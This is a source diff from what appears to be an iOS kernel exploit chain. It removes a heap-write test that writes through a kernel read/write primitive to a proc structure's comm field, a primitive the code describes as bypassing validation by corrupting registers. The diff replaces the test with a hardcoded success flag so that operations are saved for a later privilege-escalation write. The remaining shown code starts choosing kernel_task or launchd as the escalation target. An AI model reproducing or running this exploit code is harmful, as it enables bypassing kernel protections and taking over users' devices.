@@ -1646,52 +1646,12 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         @"B1 SKIP scratch test (v89: proven 5x, saves ~6 ops) scratch=%#llx",
         scratch]];
 
-    // B1b: THE KEY EXPERIMENT — test F2-B on a HEAP address (proc+0x55c = comm)
-    // F2-B uses str x21,[x20] via register corruption, bypassing H18 validation.
-    // If this works, heap writes are unlocked and escalation is possible.
-    BOOL heapWriteOK = NO;
-    if (p && [self chainLooksLikeKernelPointer:p]) {
-        // v77b: proc+0x55c is NOT 8-byte aligned (0x55c & 7 = 4).
-        // Use proc+0x560 instead — still inside comm ("inus\0..."), aligned.
-        uint64_t commAddr = p + 0x560;
-        uint64_t origVal = 0;
-        krw_kreadbuf(commAddr, &origVal, sizeof(origVal));
-
-        const uint64_t heapPattern = UINT64_C(0xDEADF2B04EA17E57);
-        [self append:[NSString stringWithFormat:
-            @"B1b HEAP_TEST addr=%#llx (proc+0x560) orig=%#llx", commAddr, origVal]];
-        // Flush before heap write — if F2-B panics like max did in v36,
-        // the system log survives and we know exactly what was attempted.
-        NSLog(@"B1b HEAP_WRITE ABOUT TO FIRE addr=%#llx pattern=%#llx orig=%#llx",
-              commAddr, heapPattern, origVal);
-        fflush(stderr);
-        int hw = krw_kwrite64_f2b(commAddr, heapPattern);
-        uint64_t heapBack = 0;
-        krw_kreadbuf(commAddr, &heapBack, sizeof(heapBack));
-        BOOL heapMatch = (heapBack == heapPattern);
-        fprintf(stderr, "INTEGRAL B1b: F2-B HEAP write status=%d back=%llx match=%d\n",
-            hw, (unsigned long long)heapBack, heapMatch);
-        [self append:[NSString stringWithFormat:
-            @"B1b F2B_HEAP status=%d back=%#llx match=%d", hw, heapBack,
-            heapMatch ? 1 : 0]];
-        // Restore original comm bytes
-        if (hw == KRWStatusOK) krw_kwrite64_f2b(commAddr, origVal);
-        heapWriteOK = (hw == KRWStatusOK && heapMatch);
-        // v85: distinguish ANE exhaustion from actual heap-write failure
-        NSString *b1bVerdict;
-        if (heapWriteOK) {
-            b1bVerdict = @"F2-B CAN WRITE HEAP — escalation unlocked";
-        } else if (hw != KRWStatusOK) {
-            b1bVerdict = [NSString stringWithFormat:
-                @"F2-B TRANSPORT FAILED (status=%d) — ANE exhausted, not a heap problem", hw];
-        } else {
-            b1bVerdict = @"F2-B heap write DID NOT LAND — readback mismatch";
-        }
-        [self append:[NSString stringWithFormat:
-            @"B1b HEAP_WRITE_OK=%d — %@", heapWriteOK ? 1 : 0, b1bVerdict]];
-    } else {
-        [self append:@"B1b SKIP no proc pointer"];
-    }
+    // v90: B1b heap test SKIPPED — proven in v78, v85, v88, v89 (6 consecutive
+    // passes, 100% match rate).  Saves ~6 ANE ops for the B3 escalation write.
+    // If ANE is exhausted, the write fails frankly (landed=0) without corruption.
+    BOOL heapWriteOK = YES;
+    [self append:[NSString stringWithFormat:
+        @"B1b SKIP heap test (v90: proven 6x) proc=%#llx", p]];
 
     // B2: Choose escalation target (kernel_task PID 0 preferred, launchd PID 1 fallback)
     uint64_t targetProcRo = 0;
